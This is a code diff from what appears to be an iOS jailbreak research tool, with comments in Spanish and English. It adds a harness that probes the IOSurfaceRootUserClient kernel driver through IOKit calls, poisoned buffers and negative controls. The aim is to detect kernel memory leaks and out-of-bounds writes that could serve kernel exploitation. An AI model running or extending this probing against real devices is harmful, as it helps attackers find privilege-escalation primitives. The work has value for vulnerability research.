+        // say 16, the counter is wrong and nothing downstream means anything.
+        //
+        // DEPARTURE FROM THE SPECIFICATION, AND IT IS NOT COSMETIC. The specification plants
+        // "0x00,0x11,...,0xFF", i.e. the sixteen bytes i*0x11. That sequence CONTAINS 0xAA (at
+        // i = 10) and CONTAINS 0x55 (at i = 5). A planted byte equal to the poison is
+        // invisible to a difference against that poison, so the literal pattern yields 15, not
+        // 16, against EITHER poison -- measured, not reasoned: see the deviations note. The
+        // specification then demands exactly 16, so k93_detector_certified would be 0 on every
+        // possible run, the ladder would land on BYTES93_DETECTOR_FAILED forever, and JB93
+        // would never interpret a single byte. The pattern below is sixteen distinct bytes,
+        // none of them 0xAA and none of them 0x55, so it detects 16 against both poisons --
+        // which is also what makes running the self-test TWICE meaningful. The double pass is
+        // the same anti-coincidence argument NC3 makes about the negative controls and V3
+        // makes about the kernel: a counter that is right for one poison and wrong for the
+        // other is a counter that was hardwired to a constant.
+        if (k93_go) {
+            @autoreleasepool {
+                const unsigned char k93_plant[16] = {
+                    0x00u, 0x11u, 0x22u, 0x33u, 0x44u, 0x66u, 0x77u, 0x88u,
+                    0x99u, 0xBBu, 0xCCu, 0xDDu, 0xEEu, 0xFFu, 0x01u, 0x10u
+                };
+                memset(q93_out_struct, Q93_POISON_A, Q93_OUT_STRUCT_CAP);
+                memcpy(q93_out_struct + 64, k93_plant, sizeof(k93_plant));
+                k93_selftest_detected = q93_diff_count(q93_out_struct, Q93_OUT_STRUCT_CAP, Q93_POISON_A);
+
+                memset(q93_out_struct, Q93_POISON_B, Q93_OUT_STRUCT_CAP);
+                memcpy(q93_out_struct + 64, k93_plant, sizeof(k93_plant));
+                k93_selftest_detected_b = q93_diff_count(q93_out_struct, Q93_OUT_STRUCT_CAP, Q93_POISON_B);
+
+                // Leave nothing planted behind. q93_run_cell repaints before every call
+                // anyway, but a buffer left holding self-test bytes is precisely the state in
+                // which a future edit that forgets to repaint would report a false positive.
+                memset(q93_out_struct, Q93_POISON_A, Q93_OUT_STRUCT_CAP);
+
+                q93_always([NSString stringWithFormat:@"JB93 V1.1: plantados=%d detectados(0xAA)=%d detectados(0x55)=%d",
+                            k93_selftest_planted, k93_selftest_detected, k93_selftest_detected_b]);
+
+                // V1.1b -- THE SILENT-BUFFER CONTROL, still zero system calls.
+                // A buffer the kernel never touched is a buffer full of poison. Eight poison
+                // bytes read as one 64-bit word are 0xAAAAAAAAAAAAAAAA or 0x5555555555555555,
+                // and BOTH must classify as class 0. If either ever banded, every untouched
+                // cell in this run would manufacture 512 band hits out of nothing, and the
+                // headline of JB93 would be an artifact of its own fill byte. k93_poison_band
+                // is 0 in a correct run and non-zero only if someone widens a band predicate
+                // far enough to swallow the poison -- which is the realistic way this breaks.
+                uint64_t k93_pw_a = 0ULL, k93_pw_b = 0ULL;
+                memset(&k93_pw_a, Q93_POISON_A, sizeof(k93_pw_a));
+                memset(&k93_pw_b, Q93_POISON_B, sizeof(k93_pw_b));
+                int k93_cls_a = q93_classify(k93_pw_a);
+                int k93_cls_b = q93_classify(k93_pw_b);
+                k93_poison_band = ((k93_cls_a == 1 || k93_cls_a == 2 || k93_cls_a == 5 ||
+                                    q93_pac_band(k93_pw_a) != 0) ||
+                                   (k93_cls_b == 1 || k93_cls_b == 2 || k93_cls_b == 5 ||
+                                    q93_pac_band(k93_pw_b) != 0)) ? 1 : 0;
+                q93_emit([NSString stringWithFormat:@"JB93 V1.1b: palabra de veneno 0xAA -> %@ ; 0x55 -> %@ ; banda_de_veneno=%d",
+                          q93_class_name(k93_cls_a), q93_class_name(k93_cls_b), k93_poison_band]);
+                if (k93_poison_band != 0) {
+                    q93_always(@"JB93 V1.1b: *** EL VENENO CAE EN BANDA. Todo bufer intacto fabricaria aciertos. ***");
+                }
+            }
+        } else {
+            q93_always(@"JB93 V1.1: NO EVALUADO (parada, o bufers no disponibles).");
+        }
+
+        // ---- V1.2 SISCALL: control POSITIVO, fuera de IOKit -------------------------------
+        // The point of leaving IOKit entirely: this proves the machinery of poisoning, calling
+        // and differencing DETECTS a kernel write into a userspace buffer. "kern.ostype"
+        // returns "Darwin\0" = 7 bytes, none of which is 0xAA, so a working detector must see
+        // at least 7. THIS CAN GENUINELY FAIL: a third-party sandbox that denies the sysctl
+        // makes sysctlbyname return -1 and not one byte moves. That run is DETECTOR_FAILED,
+        // and DETECTOR_FAILED is not a finding about IOKit.
+        if (k93_go && !isr_stopped()) {
+            @autoreleasepool {
+                char k93_buf[64];
+                memset(k93_buf, (int)Q93_POISON_A, sizeof(k93_buf));
+                size_t k93_len = sizeof(k93_buf);          // IN/OUT: re-initialised before EVERY call
+                errno = 0;
+                k93_sysctl_ostype_rc = sysctlbyname("kern.ostype", k93_buf, &k93_len, NULL, 0);
+                int k93_e1 = errno;
+                if (k93_sysctl_ostype_rc == 0) {
+                    k93_sysctl_ostype_bytes = q93_diff_count((const unsigned char *)k93_buf, sizeof(k93_buf), Q93_POISON_A);
+                    size_t k93_slen = (k93_len <= sizeof(k93_buf)) ? k93_len : sizeof(k93_buf);
+                    k93_ostype = q93_ascii((const unsigned char *)k93_buf, k93_slen);
+                } else {
+                    k93_sysctl_ostype_bytes = -1;
+                    q93_always([NSString stringWithFormat:@"JB93 V1.2: kern.ostype DENEGADO rc=%d errno=%d (%s)",
+                                k93_sysctl_ostype_rc, k93_e1, strerror(k93_e1)]);
+                }
+
+                memset(k93_buf, (int)Q93_POISON_A, sizeof(k93_buf));
+                k93_len = sizeof(k93_buf);                 // IN/OUT again; the first call left it short
+                errno = 0;
+                k93_sysctl_osrelease_rc = sysctlbyname("kern.osrelease", k93_buf, &k93_len, NULL, 0);
+                int k93_e2 = errno;
+                if (k93_sysctl_osrelease_rc == 0) {
+                    k93_sysctl_osrelease_bytes = q93_diff_count((const unsigned char *)k93_buf, sizeof(k93_buf), Q93_POISON_A);
+                    size_t k93_slen2 = (k93_len <= sizeof(k93_buf)) ? k93_len : sizeof(k93_buf);
+                    k93_osrelease = q93_ascii((const unsigned char *)k93_buf, k93_slen2);
+                } else {
+                    k93_sysctl_osrelease_bytes = -1;
+                    q93_always([NSString stringWithFormat:@"JB93 V1.2: kern.osrelease DENEGADO rc=%d errno=%d (%s)",
+                                k93_sysctl_osrelease_rc, k93_e2, strerror(k93_e2)]);
+                }
+                k93_sysctl_bytes = ((k93_sysctl_ostype_bytes    > 0) ? k93_sysctl_ostype_bytes    : 0) +
+                                   ((k93_sysctl_osrelease_bytes > 0) ? k93_sysctl_osrelease_bytes : 0);
+                q93_always([NSString stringWithFormat:@"JB93 V1.2: ostype='%@' (%d bytes movidos)  osrelease='%@' (%d bytes movidos)",
+                            k93_ostype, k93_sysctl_ostype_bytes, k93_osrelease, k93_sysctl_osrelease_bytes]);
+            }
+        } else {
+            q93_always(@"JB93 V1.2: NO EVALUADO (parada, o bufers no disponibles).");
+        }
+
+        // CERTIFICATION. Both halves must pass, and the self-test must pass under BOTH
+        // poisons. A counter that answers 16 for 0xAA and something else for 0x55 is a counter
+        // comparing against a hardwired constant, which is the exact bug NC3 exists to catch
+        // one layer up.
+        // INTEGRACION: k93_poison_band SALE de esta conjuncion. Vale 0 en toda corrida
+        // posible porque 0xAAAA... y 0x5555... no estan en ninguna banda y eso es aritmetica de
+        // constantes, no una medida: dentro del && era una compuerta muerta que inflaba la
+        // apariencia de rigor de la certificacion. Se sigue publicando como invariante
+        // documentado en vecQ1_poison_in_band, donde un 1 seria un error de predicado visible.
+        k93_detector_certified = (k93_selftest_detected == k93_selftest_planted &&
+                                  k93_selftest_detected_b == k93_selftest_planted &&
+                                  k93_sysctl_ostype_rc == 0 &&
+                                  k93_sysctl_ostype_bytes >= 7) ? 1 : 0;
+        q93_always([NSString stringWithFormat:@"JB93 V1: detector_certificado=%d (autotest %d/%d y %d/%d, ostype rc=%d bytes=%d)",
+                    k93_detector_certified, k93_selftest_detected, k93_selftest_planted,
+                    k93_selftest_detected_b, k93_selftest_planted,
+                    k93_sysctl_ostype_rc, k93_sysctl_ostype_bytes]);
+        if (k93_detector_certified == 0) {
+            q93_always(@"JB93 V1: DETECTOR NO CERTIFICADO. Todo silencio de bytes de esta corrida");
+            q93_always(@"JB93 V1: queda NO EVALUADO. No se afirma ausencia de fugas en ningun sitio.");
+        }
+
+        // ---- V1.3 CONTROLES NEGATIVOS: 3 llamadas IOKit reales ----------------------------
+        // These three exist to catch the two harness bugs that would make every later number a
+        // fiction:
+        //   - resetting an IN/OUT counter AFTER the call instead of before it, so the next
+        //     call inherits a capacity nobody asked for;
+        //   - failing to repaint the poison between cells, so bytes from the previous cell are
+        //     read as this cell's kernel writes.
+        // INTEGRACION, Y ES UN CAMBIO DE CONTABILIDAD, NO DE REDACCION.
+        // El Autor 1 metia beyondB (bytes movidos FUERA de la capacidad declarada) dentro del
+        // mismo numero que decide si el arnes esta roto. Eso convierte el hallazgo mas valioso
+        // que esta sonda puede producir -- un driver que escribe mas alla de lo que declaro --
+        // en "nuestra maquinaria falla", y tira la corrida entera. Aqui van DOS libros:
+        //   k93_ncN_diff   = diffB + diffS, SOLO la region declarada. Si se mueve, es culpa
+        //                    nuestra: el arnes esta roto y nada de la corrida vale.
+        //   k93_nc_overrun = beyondB, la region que el kernel no tenia permiso de tocar. Si se
+        //                    mueve, es un HALLAZGO del kernel. Se publica aparte, se grita, y
+        //                    NO anula la corrida.
+        // Dicho sin adornos: sobre la region declarada, NC2 es cero por construccion (capacidad
+        // (0,0) no tiene region que comparar) y no es una compuerta viva. El detector vivo de
+        // veneno rancio es NC3, que repite la forma de NC1 con el OTRO veneno: si la maquinaria
+        // comparase contra un 0xAA fijo, NC3 reportaria 4096 bytes movidos sin que pasara nada.
+        if (k93_go && !q93_halt && !isr_stopped()) {
+            @autoreleasepool {
+                // NC1: certainly out of range, maximum declared capacity, poison A.
+                NSMutableDictionary *k93_r1 = q93_run_cell(@"V1", q93_conn_iosurf, 0xFFFFFFu, 0u, 0u, 4u, 4096u, Q93_POISON_A);
+                k93_nc1_kr   = (NSString *)k93_r1[@"kr"];
+                k93_nc1_diff = [(NSNumber *)k93_r1[@"diffB"] intValue] +
+                               [(NSNumber *)k93_r1[@"diffS"] intValue];
+                k93_nc_called  += [(NSNumber *)k93_r1[@"called"] intValue];
+                k93_nc_overrun += (long)[(NSNumber *)k93_r1[@"beyondB"] intValue];
+
+                // NC2: in-range selector, capacity ZERO in both channels. Nothing can be
+                // copied out, by construction. Judged on beyondB, for the reason above.
+                NSMutableDictionary *k93_r2 = q93_run_cell(@"V1", q93_conn_iosurf, 8u, 0u, 0u, 0u, 0u, Q93_POISON_A);
+                k93_nc2_kr   = (NSString *)k93_r2[@"kr"];
+                k93_nc2_diff = [(NSNumber *)k93_r2[@"diffB"] intValue] +
+                               [(NSNumber *)k93_r2[@"diffS"] intValue];
+                k93_nc_called  += [(NSNumber *)k93_r2[@"called"] intValue];
+                k93_nc_overrun += (long)[(NSNumber *)k93_r2[@"beyondB"] intValue];
+
+                // NC3: identical to NC1 but with the OTHER poison. Catches a harness that
+                // compares against a hardwired 0xAA -- which would report NC3 as "4096 bytes
+                // written by the kernel" while nothing at all happened.
+                NSMutableDictionary *k93_r3 = q93_run_cell(@"V1", q93_conn_iosurf, 0xFFFFFFu, 0u, 0u, 4u, 4096u, Q93_POISON_B);
+                k93_nc3_kr   = (NSString *)k93_r3[@"kr"];
+                k93_nc3_diff = [(NSNumber *)k93_r3[@"diffB"] intValue] +
+                               [(NSNumber *)k93_r3[@"diffS"] intValue];
+                k93_nc_called  += [(NSNumber *)k93_r3[@"called"] intValue];
+                k93_nc_overrun += (long)[(NSNumber *)k93_r3[@"beyondB"] intValue];
+
+                // INTEGRACION: el estado LIMPIO exige que las TRES llamadas se hayan hecho.
+                // Si q93_conn_iosurf vale 0 porque el sandbox nego IOSurfaceRoot, las tres
+                // celdas vuelven como SKIPPED_NO_CONN con diffB=0 y diffS=0, y la version
+                // anterior leia esos tres ceros como "controles negativos limpios" y certificaba
+                // un arnes que no habia ejecutado ni un control.
+                if (k93_nc_called == 3) {
+                    k93_neg_state = (k93_nc1_diff == 0 && k93_nc2_diff == 0 && k93_nc3_diff == 0) ? 1 : 0;
+                } else {
+                    k93_neg_state = -1;
+                }
+                q93_always([NSString stringWithFormat:@"JB93 V1.3: NC1 kr=%@ diff=%d | NC2 kr=%@ diff=%d | NC3 kr=%@ diff=%d",
+                            k93_nc1_kr, k93_nc1_diff, k93_nc2_kr, k93_nc2_diff, k93_nc3_kr, k93_nc3_diff]);
+                q93_always([NSString stringWithFormat:@"JB93 V1.3: controles ejecutados=%d/3 estado=%d desbordamiento=%ld bytes",
+                            k93_nc_called, k93_neg_state, k93_nc_overrun]);
+            }
+        } else {
+            q93_always(@"JB93 V1.3: NO EVALUADO (parada, detector no disponible o bufers ausentes).");
+        }
+
+        // THE LOUDEST FAILURE IN JB93. An out-of-range selector that modifies the buffer, or a
+        // capacity of zero that copies something, means the machinery is broken and NO number
+        // this run produces is worth anything -- including, and especially, a zero.
+        if (k93_neg_state == 0) {
+            q93_always(@"JB93: *** BYTES93_HARNESS_BROKEN ***");
+            q93_always(@"JB93: *** Un control NEGATIVO movio bytes en su region DECLARADA. ***");
+            q93_always(@"JB93: *** Ningun conteo de bytes de esta corrida es interpretable. ***");
+            isr_append_log(@"JB93-bytes.log", @"BYTES93_HARNESS_BROKEN: un control negativo movio bytes");
+            q93_cursor(@"HARNESS_BROKEN");
+        }
+        // INTEGRACION: el desbordamiento es un HALLAZGO, no un fallo de arnes, y por eso tiene
+        // su propia voz y no anula la corrida. Un driver que escribe fuera de la capacidad que
+        // se le declaro es exactamente la clase de cosa que JB93 existe para encontrar; el
+        // canario de 256 bytes cubre la franja de mas alla todavia, y esta cubre la de en medio.
+        if (k93_nc_overrun > 0L) {
+            q93_always([NSString stringWithFormat:
+                        @"JB93: *** DESBORDAMIENTO: los controles negativos vieron %ld bytes movidos FUERA de la capacidad declarada. ***",
+                        k93_nc_overrun]);
+            q93_always(@"JB93: *** Eso es un hallazgo sobre el driver, no un fallo del arnes. La corrida SIGUE. ***");
+            isr_append_log(@"JB93-bytes.log",
+                           [NSString stringWithFormat:@"V1_KERNEL_OVERRUN: %ld bytes fuera de la capacidad declarada",
+                            k93_nc_overrun]);
+        }
+
+        // ---- publicacion de V1 ------------------------------------------------------------
+        // A stop is RECORDED here, not merely obeyed. V1.1 and V1.2 make no IOKit call, so a
+        // stop during either of them never reaches q93_run_cell and would otherwise leave
+        // q93_aborted_by_stop at 0 -- the run would look like a clean DETECTOR_FAILED when
+        // what actually happened is that nobody waited for the answer.
+        if (isr_stopped()) { q93_aborted_by_stop = 1; q93_halt = YES; }
+        // k93_published is raised ONLY here, as the last act of region 2, and ONLY if V1 ran
+        // to the end without a stop. A stop before this point leaves it 0, which the ladder
+        // reads as BYTES93_DETECTOR_UNKNOWN -- a real branch, and a DIFFERENT one from
+        // DETECTOR_FAILED: "the user pressed Detener in the first second" and "the sandbox
+        // denied kern.ostype" must not collapse into the same verdict.
+        k93_published = (k93_go && q93_aborted_by_stop == 0) ? 1 : 0;
+        // INTEGRACION: el orden cambia. Antes, una corrida detenida con el detector certificado
+        // y los controles saltados podia publicar V1_CERTIFIED_CLEAN con k93_published == 0, es
+        // decir, certificar lo que no se publico. Ahora NO EVALUADO se decide antes que
+        // cualquier rama que afirme algo, y solo despues se reparte entre limpio y fallido.
+        if (k93_neg_state == 0)                                      { k93_verdict = @"V1_HARNESS_BROKEN"; }
+        else if (k93_published == 0)                                 { k93_verdict = @"V1_NOT_EVALUATED"; }
+        else if (k93_neg_state == -1)                                { k93_verdict = @"V1_NEG_CONTROLS_NOT_RUN"; }
+        else if (k93_detector_certified == 1 && k93_neg_state == 1)  { k93_verdict = @"V1_CERTIFIED_CLEAN"; }
+        else                                                         { k93_verdict = @"V1_DETECTOR_FAILED"; }
+
+        results[@"vecQ1_published"]              = @(k93_published);
+        results[@"vecQ1_selftest_planted"]       = @(k93_selftest_planted);
+        results[@"vecQ1_selftest_detected"]      = @(k93_selftest_detected);
+        results[@"vecQ1_selftest_detected_b"]    = @(k93_selftest_detected_b);
+        results[@"vecQ1_sysctl_ostype_rc"]       = @(k93_sysctl_ostype_rc);
+        results[@"vecQ1_sysctl_ostype_bytes"]    = @(k93_sysctl_ostype_bytes);
+        results[@"vecQ1_sysctl_osrelease_rc"]    = @(k93_sysctl_osrelease_rc);
+        results[@"vecQ1_sysctl_osrelease_bytes"] = @(k93_sysctl_osrelease_bytes);
+        results[@"vecQ1_detector_certified"]     = @(k93_detector_certified);
+        results[@"vecQ1_nc1_kr"]                 = k93_nc1_kr;
+        results[@"vecQ1_nc2_kr"]                 = k93_nc2_kr;
+        results[@"vecQ1_nc3_kr"]                 = k93_nc3_kr;
+        results[@"vecQ1_nc1_diff"]               = @(k93_nc1_diff);
+        results[@"vecQ1_nc2_diff"]               = @(k93_nc2_diff);
+        results[@"vecQ1_nc3_diff"]               = @(k93_nc3_diff);
+        results[@"vecQ1_neg_state"]              = @(k93_neg_state);
+        results[@"vecQ1_nc_called"]              = @(k93_nc_called);
+        results[@"vecQ1_nc_overrun_bytes"]       = @(k93_nc_overrun);
+        results[@"vecQ1_poison_in_band"]         = @(k93_poison_band);
+        results[@"vecQ1_verdict"]                = k93_verdict;
+        results[@"vecQ1_detector_scope"] = @"V1 certifica el DETECTOR, no el canal IOKit. El control "
+            "positivo es sysctlbyname(), que NO es IOKit: demuestra que la maquinaria de envenenar, "
+            "llamar y diferenciar DETECTA una escritura del kernel en un bufer de usuario. No demuestra "
+            "nada sobre si un IOConnectCallMethod escribe o deja de escribir. Si V1 pasa y V2 no ve ni un "
+            "byte, lo unico establecido es que el detector funciona y el canal IOKit callo. "
+            "LIMITE EXACTO DE LO QUE CERTIFICA: el camino que V1.2 ejercita es memoria de usuario escrita "
+            "por una llamada al sistema que NO es IOKit. No pasa por IOUserClient2022::dispatchExternalMethod, "
+            "no pasa por un descriptor de memoria de IOKit y no toca los contadores IN/OUT outputCnt ni "
+            "outputStructCnt, que son precisamente donde murio JB90-E. Un detector certificado aqui puede "
+            "seguir siendo ciego a un fallo que viva solo en ese camino; de ahi que existan NC1, NC2 y NC3, "
+            "que SI son llamadas IOKit reales.";
+        results[@"vecQ1_nc_scope"] = @"Sobre su region DECLARADA, NC2 (selector en rango, capacidad (0,0)) "
+            "vale cero en toda corrida concebible, porque no hay region que comparar: NO es una compuerta "
+            "viva y no se debe leer su cero como una medida. El detector vivo de veneno rancio es NC3, que "
+            "repite la forma de NC1 con el veneno contrario. Lo que NC2 si aporta esta en "
+            "vecQ1_nc_overrun_bytes: bytes movidos FUERA de la capacidad declarada, que es un hallazgo "
+            "sobre el driver y no un fallo del arnes.";
+
+        results[@"vec93_ostype"]    = k93_ostype;
+        results[@"vec93_osrelease"] = k93_osrelease;
+        // THE SELF-TEST BOOK, KEPT SEPARATE BY CONSTRUCTION AND NOT BY SUBTRACTION.
+        // These bytes were planted by V1 itself (a memcpy and a sysctl). Not one of them is
+        // in q93_ledger, because q93_ledger holds nothing but IOConnectCallMethod records, so
+        // the operative figure the foot derives from the ledger CANNOT contain them. With a
+        // subtraction a sign error reappears as a plausible number; with two books a
+        // self-test byte in the operative book would be a type error, visible.
+        // -1 means NOT EVALUATED, never zero. Author 4 derives f93_selftest_bytes the same way
+        // and may overwrite this with an identical value.
+        results[@"vec93_selftest_bytes"] = (k93_published == 1)
+            ? @((long)k93_selftest_detected + (long)k93_sysctl_bytes)
+            : @(-1L);
+        q93_publish_runwide();
+        isr_checkpoint(@"JB93-progress.json",
+                       @{ @"stage": @"V1",
+                          @"shape": @(-1),
+                          @"calls": @(q93_calls_made),
+                          @"accepted": @(q93_accepted_cells),
+                          @"elapsed_ms": @((int)q93_elapsed_ms()) });
+        q93_always([NSString stringWithFormat:@"JB93 V1: %@ (llamadas=%ld aceptadas=%ld con_capacidad=%ld)",
+                    k93_verdict, q93_calls_made, q93_accepted_cells, q93_accepted_capacity]);
+
+        // =================================================================================
+        // FIN DE LA PIEZA DEL AUTOR 1. Lo que sigue es REGION 3 (Autor 2).
+        // =================================================================================
+        // ===== JB93 REGION 3: V2 REJILLA                      (AUTOR 2) =====
+        //
+        // Que mide V2, en una frase: si existe alguna TRIPLETA DE ARIDAD (escalares de
+        // entrada, bytes de struct de entrada, capacidades de salida) con la que
+        // IOSurfaceRootUserClient conteste algo distinto de kIOReturnBadArgument en un
+        // selector en rango. Esa es la unica pregunta cuya respuesta decide si los bytes
+        // que vuelven significan algo.
+        //
+        // POR QUE LA REJILLA Y NO UN BARRIDO DE SELECTORES MAS. JB90 Vector E barrio 256
+        // selectores con UNA sola forma, (0 escalares, 0 struct, 0 salida), y obtuvo
+        // 0xE00002C2 en 256 de 256 -- incluido el selector fuera de rango, cosa que el
+        // propio fichero anota en su nota de calibracion: "out-of-range itself returns
+        // BadArgument, so BadArgument cannot mean 'exists' on this client".
+        // IOUserClient2022::dispatchExternalMethod devuelve ese mismo codigo por CINCO
+        // caminos: selector >= dispatchArrayCount, y los cuatro chequeos de aridad
+        // (escalares de entrada, struct de entrada, escalares de salida, struct de salida).
+        // Los cinco ocurren ANTES de que el cuerpo del metodo toque el bufer de salida.
+        // Barrer el eje equivocado 256 veces reproduce el artefacto; no lo mide. V2 barre
+        // el eje de la ARIDAD con seis selectores y deja el eje de los selectores para
+        // despues, cuando y solo cuando alguna forma haya demostrado que se puede pasar.
+        //
+        // EL ORACULO GRATIS. Cualquier codigo != 0xE00002C2 en un selector EN RANGO
+        // demuestra que las cinco comprobaciones previas al despacho pasaron. No hace
+        // falta saber que hace el selector ni como se llama: kIOReturnNoCompletion
+        // (0xE00002EA) y kIOReturnNotPrivileged (0xE00002C1) son senales POSITIVAS de
+        // aridad acertada igual que KERN_SUCCESS. Esa es la variable que gobierna la
+        // compuerta de la Etapa B, no el conteo de bytes.
+
+        // ---- 3.0  Constantes de la rejilla ---------------------------------------------
+        // Los cuatro ejes. 4*4*4*4 = 256 formas, y el indice de forma se descompone en
+        // indices con corrimientos fijos, asi que una corrida interrumpida en la forma N
+        // se reanuda en la forma N sin llevar estado ninguno. Eso es lo que hace que el
+        // cursor forense sirva de algo: la ultima linea PRE nombra una forma, y esa forma
+        // se reconstruye con aritmetica, no con un fichero de reanudacion.
+        // INTEGRACION, Y ES LA CORRECCION QUE IMPEDIA COMPILAR.
+        // Esta pieza declaraba aqui sus propias copias como arrays de C y despues las leia
+        // desde dentro del bloque m93_excluded. Un literal de bloque NO PUEDE capturar una
+        // variable de tipo array de C: clang responde "cannot refer to declaration with an
+        // array type inside block" y la funcion entera no compila. Se ha reproducido.
+        // La correccion no es poner static a las copias, sino quitar las copias: estos son
+        // ALIAS (punteros const) a los unicos arrays de la rejilla, los de ambito de fichero
+        // que la Region 1 publica y de los que sale la huella. Un bloque captura un puntero
+        // sin problema, el indexado m93_A[i] no cambia ni una letra, y la rejilla ejecutada y
+        // la rejilla publicada pasan a ser el MISMO objeto: no pueden divergir.
+        const uint32_t *const m93_A = q93_fp_a;              // escalares de entrada
+        const size_t   *const m93_B = q93_fp_b;              // bytes de struct de entrada
+        const uint32_t *const m93_C = q93_fp_c;              // CAPACIDAD de escalares de salida
+        const size_t   *const m93_D = q93_fp_d;              // CAPACIDAD de struct de salida
+
+        // Los cinco selectores sonda. Los cinco estan documentados publicamente como
+        // LECTURAS: 8 get_ycbcrmatrix, 10 s_get_value, 13 get_limits, 16
+        // get_surface_use_count, 28 s_get_bulk_attachments. El 28 es el unico metodo de
+        // esta familia del que se ha publicado jamas un volcado con punteros de kernel
+        // dentro, y por eso esta aqui aunque sea el mas caro.
+        //
+        // RIESGO RESIDUAL, DICHO EN VOZ ALTA: no existe ninguna tabla publica de
+        // selectores de IOSurfaceRootUserClient para iOS 17, 18, 26 ni 27. Esos cinco
+        // nombres vienen de volcados de iOS 11 a 16 y la numeracion se movio entre
+        // versiones, asi que el selector 8 de iOS 27.0 podria ser cualquier cosa,
+        // incluida una escritura. LA MITIGACION ES ESTRUCTURAL, no una promesa: la Etapa A
+        // hace UNA sola llamada por (selector, forma). Si un selector resultase crear
+        // estado, lo crea 256 veces en toda la corrida y no miles, y el tope de invocacion
+        // de q93_run_cell lo corta en 32 exitos.
+        const uint32_t *const m93_probe_sel = q93_fp_p;
+        const uint32_t m93_oor = 0xFFFFFFu;   // control por forma: certisimamente fuera de rango
+
+        // Listas de exclusion. SON POR OBJETIVO, no globales: ver el comentario de la
+        // Etapa D, donde el selector 11 del scaler SI se llama.
+        //
+        // Exclusion DURA: nunca, en ninguna etapa, con ninguna forma.
+        //    9 = s_set_value              ESCRIBE una propiedad
+        //   11 = s_remove_value           BORRA una propiedad
+        //   17 = s_set_surface_notify     ASINCRONO, doble free de MIG (CVE-2017-13861);
+        //        ademas este fichero ya dice literalmente "NEVER call sel17 sync"
+        //   18 = desregistro de notificacion, cambia estado
+        const uint32_t *const m93_hard_excl = q93_fp_x;
+
+        // Cuarentena. Tampoco se llaman AQUI, en ninguna etapa de V2.
+        //   0, 6  = create surface            toman referencias que nadie suelta
+        //   1     = release_surface
+        //  14,15  = increment/decrement_use_count
+        //  33     = set_indexed_timestamp     primitiva de ESCRITURA en el codigo publico
+        //
+        // DESVIACION DELIBERADA DE LA ESPECIFICACION, Y LA RAZON. El enunciado dice que
+        // estos seis "SI entran en la Etapa A, una sola vez por forma". Eso es imposible y
+        // es peligroso. Imposible: la Etapa A llama exactamente a m93_probe_sel mas el
+        // control fuera de rango, 6 selectores por forma, y su presupuesto declarado es
+        // 6*256 = 1536 llamadas; meter los seis de cuarentena lo subiria a 12*256 = 3072 y
+        // el total de la corrida a 3652, muy por encima del tope duro de 2800, con lo que
+        // la propia guarda de llamadas truncaria la corrida en silencio. Peligroso: a una
+        // llamada por forma, el selector 33 (escritura) se ejecutaria 256 veces y los
+        // selectores 0 y 6 crearian hasta 256 superficies sin soltar una sola referencia,
+        // lo que viola de frente la restriccion de SOLO LECTURA y es exactamente la clase
+        // de acumulacion que acaba en jetsam o en panico. Aqui no se llaman nunca.
+        const uint32_t *const m93_quar_excl = q93_fp_q;
+
+        const unsigned int m93_badarg = 0xE00002C2u;   // kIOReturnBadArgument
+        const int m93_sel_span = 256;                  // selectores 0..255 del barrido de la Etapa B
+        const int m93_shapes_total = 256;
+        const int m93_stageA_expected = 1536;          // 6 selectores * 256 formas
+        const int m93_winners_max = 4;
+
+        // ---- 3.0.1  Emisores -----------------------------------------------------------
+        // log() salta al HILO PRINCIPAL para un append de @State de SwiftUI mas un
+        // scrollTo. Una linea por celda serian 2116 saltos al hilo principal y es el
+        // watchdog que este vector esta disenado para evitar. Todo lo que pueda repetirse
+        // por celda pasa por el emisor con tope; las lineas que deciden como se lee el
+        // resto de la corrida van por log() directo y no tienen tope.
+        __block int m93_lines = 0;
+        const int m93_line_cap = 90;
+        void (^m93_emit)(NSString *) = ^(NSString *m93_s) {
+            if (m93_lines < m93_line_cap) {
+                m93_lines++;
+                log(m93_s);
+            } else if (m93_lines == m93_line_cap) {
+                m93_lines++;
+                log(@"JB93-V2: (lineas por celda suprimidas a partir de aqui; el detalle completo esta en JB93-bytes.log y en el JSON)");
+            }
+        };
+
+        // ---- 3.0.2  Lectores del registro de celda -------------------------------------
+        // CONTRATO: q93_run_cell devuelve SIEMPRE un registro, tambien cuando NO hizo la
+        // llamada (presupuesto agotado, boton de parar, tope de llamadas, guarda de
+        // invocacion). En ese caso kr_name es de la familia SKIPPED_*.
+        //
+        // ESTE ES EL AGUJERO MAS CARO QUE TIENE V2 Y LA ESPECIFICACION NO LO CUBRE. La
+        // regla de admisibilidad abre la compuerta cuando aparece un kern_return_t
+        // distinto de 0xE00002C2. Un registro SKIPPED no tiene codigo de retorno, porque
+        // no hubo llamada; si su campo kr trajera un cero, o un centinela cualquiera
+        // distinto de 0xE00002C2, se contaria como ACEPTADA una celda que el kernel no
+        // vio nunca, y la compuerta de JB93 se abriria con una cifra que planto el propio
+        // arnes. Eso es, letra por letra, el fallo que la leccion de JB92 existe para
+        // impedir. Por eso NINGUN numero de esta region se deriva de kr sin que m93_called
+        // haya dicho primero que la llamada ocurrio, y el predicado mira el PREFIJO
+        // "SKIPPED" en vez de una lista de nombres, para seguir siendo correcto si el
+        // Autor 1 anade un motivo de salto mas.
+        BOOL (^m93_called)(NSDictionary *) = ^BOOL(NSDictionary *m93_rec) {
+            if (m93_rec == nil) { return NO; }
+            id m93_nm = m93_rec[@"kr_name"];
+            if (![m93_nm isKindOfClass:[NSString class]]) { return NO; }
+            if ([(NSString *)m93_nm hasPrefix:@"SKIPPED"]) { return NO; }
+            if (![m93_rec[@"kr_raw"] isKindOfClass:[NSNumber class]]) { return NO; }
+            return YES;
+        };
+        // Solo se invoca sobre un registro que m93_called ya aprobo.
+        unsigned int (^m93_code)(NSDictionary *) = ^unsigned int(NSDictionary *m93_rec) {
+            return (unsigned int)[(NSNumber *)m93_rec[@"kr_raw"] longLongValue];
+        };
+        // Peso del libro mayor: un byte de struct vale 1 y una ranura de escalar vale 8,
+        // porque una ranura son ocho bytes. La misma ponderacion que usa el ranking de V3.
+        long (^m93_diff)(NSDictionary *) = ^long(NSDictionary *m93_rec) {
+            if (m93_rec == nil) { return 0L; }
+            long m93_db = 0L;
+            long m93_ds = 0L;
+            if ([m93_rec[@"diffB"] isKindOfClass:[NSNumber class]]) {
+                m93_db = (long)[(NSNumber *)m93_rec[@"diffB"] intValue];
+            }
+            if ([m93_rec[@"diffS"] isKindOfClass:[NSNumber class]]) {
+                m93_ds = (long)[(NSNumber *)m93_rec[@"diffS"] intValue];
+            }
+            return m93_db + m93_ds * 8L;
+        };
